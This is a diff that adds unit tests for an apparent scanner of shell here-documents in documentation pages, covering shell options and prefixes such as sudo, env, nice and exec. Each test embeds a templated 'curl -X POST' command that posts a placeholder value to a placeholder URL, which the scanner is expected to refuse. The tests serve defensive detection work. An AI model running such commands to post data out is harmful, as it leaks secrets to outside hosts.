@@ -197,8 +197,33 @@ class ShellHereDocumentTests(Verdicts):
                 self.assertRefused(page, UNKNOWN, line=4)
                 self.assertAccepted(page.replace(BAD, GOOD))
 
+    def test_a_shell_option_value_is_no_script_operand(self) -> None:
+        for shell in (
+            "bash -o pipefail", "bash -eo pipefail", "bash +o posix", "sh -o errexit -s", "bash -O extglob",
+            "bash +O extglob", "bash --rcfile rc", "bash --init-file rc -s -- arg",
+        ):
+            with self.subTest(shell=shell):
+                page = fence(f"{shell} <<'EOF'", "set -e", f"curl -X POST {URL} -d '{BAD}'", "EOF")
+                self.assertRefused(page, UNKNOWN, line=4)
+                self.assertAccepted(page.replace(BAD, GOOD))
+
+    def test_a_shell_run_through_a_command_prefix_reads_its_script(self) -> None:
+        for shell in (
+            "sudo bash", "sudo -u root bash", "sudo -uroot -E bash", "sudo -E -- bash -e", "/usr/bin/sudo /bin/bash",
+            "env bash", "env -i FOO=1 bash", "env -u HOME sh", "time bash", "time -p sh", "nice -n 5 bash",
+            "nice -10 bash", "command bash", "exec bash", "exec -a name bash", "sudo env FOO=1 bash -o pipefail",
+        ):
+            with self.subTest(shell=shell):
+                page = fence(f"{shell} <<'EOF'", "set -e", f"curl -X POST {URL} -d '{BAD}'", "EOF")
+                self.assertRefused(page, UNKNOWN, line=4)
+                self.assertAccepted(page.replace(BAD, GOOD))
+
     def test_a_here_document_fed_to_another_program_is_data(self) -> None:
-        for program in ("cat", "tee script.sh", "python3 -", "sh -c 'echo hi'", "bash -ec 'echo hi'", "bash script.sh", "sh -- script.sh"):
+        for program in (
+            "cat", "tee script.sh", "python3 -", "sh -c 'echo hi'", "bash -ec 'echo hi'", "bash script.sh", "sh -- script.sh",
+            "bash -o pipefail script.sh", "bash --rcfile rc script.sh", "sudo cat", "sudo bash -c 'echo hi'",
+            "sudo -l bash", "command -v bash", "time python3 -", "env -S 'bash -e'", "nice -n 5 tee out.sh",
+        ):
             with self.subTest(program=program):
                 self.assertUnseen(fence(f"{program} <<'EOF'", f"curl -X POST {URL} -d '{BAD}'", "EOF"))
 
